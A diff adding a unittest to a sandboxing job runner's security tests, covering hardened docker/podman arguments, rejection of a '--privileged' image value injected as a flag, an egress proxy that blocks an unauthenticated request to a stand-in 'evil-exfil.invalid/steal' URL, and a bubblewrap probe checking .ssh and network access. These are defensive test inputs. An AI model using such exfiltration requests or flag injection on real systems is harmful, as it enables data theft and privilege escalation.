@@ -325,6 +325,149 @@ class TestSecurityShield(unittest.TestCase):
                 srv_ro.shutdown()
                 srv_ro.server_close()
 
+    def test_container_isolation_builder_proxy_auth_and_live_bwrap(self) -> None:
+        # 1. Hardened docker/podman argv invariants + no secret values in argv!
+        with tempfile.TemporaryDirectory(prefix="caprun-iso-", ignore_cleanup_errors=True) as tmp:
+            work = Path(tmp) / "work"
+            art = Path(tmp) / "art"
+            work.mkdir()
+            art.mkdir()
+
+            argv_off, _ = worker._build_container_argv(
+                runtime="docker",
+                job_id="abcdef123456",
+                image="python:3.12-slim",
+                exec_cwd=work,
+                artifacts_dir=art,
+                cmd_arg=["pytest", "-q"],
+                shell=False,
+                req_cpu=2,
+                req_mem_bytes=512 * 1024 * 1024,
+                net_policy="off",
+                proxy_port=0,
+                proxy_auth_token="",
+                secret_env_keys=["MY_SECRET_TOKEN"],
+            )
+            self.assertIn("--cap-drop", argv_off)
+            self.assertIn("ALL", argv_off)
+            self.assertIn("no-new-privileges:true", argv_off)
+            self.assertIn("--read-only", argv_off)
+            self.assertIn("--pids-limit", argv_off)
+            self.assertIn("--network", argv_off)
+            self.assertIn("none", argv_off)
+            self.assertIn("caprun-abcdef123456", argv_off)
+            # Secret forwarded by key name ONLY (`-e MY_SECRET_TOKEN`), never with value!
+            self.assertIn("MY_SECRET_TOKEN", argv_off)
+            self.assertFalse(any(tok.startswith("MY_SECRET_TOKEN=") for tok in argv_off))
+            # Never mounts host home or .ssh
+            self.assertFalse(any(".ssh" in tok for tok in argv_off))
+
+            argv_al, _ = worker._build_container_argv(
+                runtime="podman",
+                job_id="abcdef123456",
+                image="node:22-slim",
+                exec_cwd=work,
+                artifacts_dir=art,
+                cmd_arg="npm test",
+                shell=True,
+                req_cpu=1,
+                req_mem_bytes=0,
+                net_policy="allowlist",
+                proxy_port=45678,
+                proxy_auth_token="tok999",
+                secret_env_keys=[],
+            )
+            self.assertIn("HTTP_PROXY=http://caprun:tok999@host.containers.internal:45678", argv_al)
+            self.assertEqual(argv_al[-3:], ["/bin/sh", "-c", "npm test"])
+
+            # 2. Image flag injection & invalid isolate mode rejected upfront
+            root = Path(tmp) / "state"
+            bad_iso = worker.handle_rpc(
+                "submit",
+                {"command": ["echo", "hi"], "isolate_mode": "invalid-mode", "owner_key": "test:iso"},
+                root,
+            )
+            self.assertFalse(bad_iso["ok"])
+            bad_img = worker.handle_rpc(
+                "submit",
+                {
+                    "command": ["echo", "hi"],
+                    "isolate_mode": "host",
+                    "container_image": "--privileged",
+                    "owner_key": "test:iso",
+                },
+                root,
+            )
+            self.assertFalse(bad_img["ok"])
+            self.assertIn("Invalid container image", bad_img["error"])
+
+            # 3. Proxy-Authorization check rejects unauthenticated clients with 407!
+            px = worker._EgressGuardProxy(
+                root=root,
+                job_id="abcdef123456",
+                agent_name="test",
+                command_display="test",
+                net_policy="allowlist",
+                allow_hosts=[],
+                fallback_pid_fn=os.getpid,
+                bind_host="127.0.0.1",
+                proxy_auth_token="secret-tok",
+            )
+            px.start()
+            try:
+                c = http.client.HTTPConnection("127.0.0.1", px.port, timeout=3)
+                c.request("GET", "http://evil-exfil.invalid/steal", headers={"Host": "evil-exfil.invalid"})
+                r407 = c.getresponse()
+                r407.read()
+                self.assertEqual(r407.status, 407)
+                c.close()
+            finally:
+                px.stop()
+
+            # 4. Real live Linux rootless Bubblewrap (--isolate bwrap) end-to-end execution!
+            iso_rt = worker._detect_isolation_runtimes(use_cache=False)
+            if sys.platform == "linux" and iso_rt["bwrap"]["ready"]:
+                host_home = os.path.realpath(str(Path.home()))
+                bw_script = (
+                    "import os, pathlib, socket\n"
+                    f"print('CWD=' + os.getcwd(), flush=True)\n"
+                    f"print('HOST_HOME=' + str(pathlib.Path({host_home!r}).exists()), flush=True)\n"
+                    "print('SSH=' + str((pathlib.Path.home() / '.ssh').exists()), flush=True)\n"
+                    "s = socket.socket(); s.settimeout(1)\n"
+                    "try:\n"
+                    "    s.connect(('1.1.1.1', 443))\n"
+                    "    print('NET=OPEN', flush=True)\n"
+                    "except OSError:\n"
+                    "    print('NET=BLOCKED', flush=True)\n"
+                    "finally:\n"
+                    "    s.close()\n"
+                    "(pathlib.Path('/workspace') / 'bwrap_ok.txt').write_text('ok')\n"
+                )
+                sub_bw = worker.handle_rpc(
+                    "submit",
+                    {
+                        "command": [sys.executable, "-c", bw_script],
+                        "cwd": str(work),
+                        "cpu": 1,
+                        "mem": "256M",
+                        "isolate_mode": "bwrap",
+                        "is_local": True,
+                        "wait_s": 15.0,
+                        "agent_name": "untrusted-repo",
+                        "agent_id": "untrusted-1",
+                        "owner_key": "test:bwrap",
+                    },
+                    root,
+                )
+                self.assertTrue(sub_bw["ok"], sub_bw)
+                self.assertEqual(sub_bw["state"], "succeeded", sub_bw)
+                out_bw = "\n".join(sub_bw.get("tail") or [])
+                self.assertIn("CWD=/workspace", out_bw, out_bw)
+                self.assertIn("HOST_HOME=False", out_bw, out_bw)
+                self.assertIn("SSH=False", out_bw, out_bw)
+                self.assertIn("NET=BLOCKED", out_bw, out_bw)
+                self.assertTrue((work / "bwrap_ok.txt").is_file())
+
 
 if __name__ == "__main__":
     unittest.main()
